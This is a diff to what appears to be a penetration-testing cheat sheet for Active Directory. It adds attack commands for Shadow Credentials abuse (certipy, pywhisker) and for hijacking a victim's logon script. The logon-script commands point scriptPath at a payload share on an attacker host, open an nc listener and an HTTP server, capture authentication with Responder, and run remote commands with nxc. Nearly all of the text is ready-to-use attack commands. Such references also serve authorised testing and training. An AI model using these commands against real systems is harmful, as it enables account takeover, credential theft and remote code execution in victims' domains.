@@ -147,6 +147,10 @@ Add-DomainObjectAcl -TargetIdentity 'DC=<DOMAIN>,DC=<TLD>' -PrincipalIdentity '<
 Requires `WriteProperty (msDS-KeyCredentialLink)`, `GenericWrite`, or `GenericAll` on a user or computer, plus Domain Functional Level >= 2016 or an ADCS CA supporting PKINIT. Adds a controlled keypair to authenticate via PKINIT and recover the TGT and NT hash without changing the victim's password.
 
 ```bash
+# Enumerate ADCS / existing shadow credentials first
+certipy find -u '<USERNAME>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP> -vulnerable -stdout
+python3 pywhisker.py -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' --target '<TARGET_USER>' --action list --dc-ip <DC_IP>
+
 # Certipy all-in-one (adds key credential, gets TGT & NT hash, cleans up)
 certipy shadow auto -u '<USERNAME>@<DOMAIN>' -p '<PASSWORD>' -account '<TARGET_USER>' -dc-ip <DC_IP>
 
@@ -181,10 +185,17 @@ Whisker.exe remove /target:<TARGET_USER> /domain:<DOMAIN> /dc:<DC_FQDN> /remove:
 Requires `WriteProperty (scriptPath)`, `GenericWrite`, or `GenericAll` on a user. Points the victim's logon script to an attacker-controlled UNC share so it executes in the victim's context on next logon.
 
 ```bash
-# Host payload share with impacket-smbserver and update scriptPath
+# Host payload share / listener and update scriptPath
 impacket-smbserver share /tmp/scripts -smb2support
+python3 -m http.server 8080
+nc -lvnp 4444
 bloodyAD --host <DC_IP> -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' \
   set object '<TARGET_USER>' scriptPath -v '\\<ATTACKER_IP>\share\<SCRIPT>.bat'
+
+# Trigger/capture UNC auth or update SYSVOL domain logon scripts (requires DA / SYSVOL write)
+sudo responder -I <INTERFACE> -dwv
+nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -x 'gpupdate /force'
+impacket-smbclient -k -no-pass '//<DC_FQDN>/SYSVOL'
 ```
 
 ```powershell
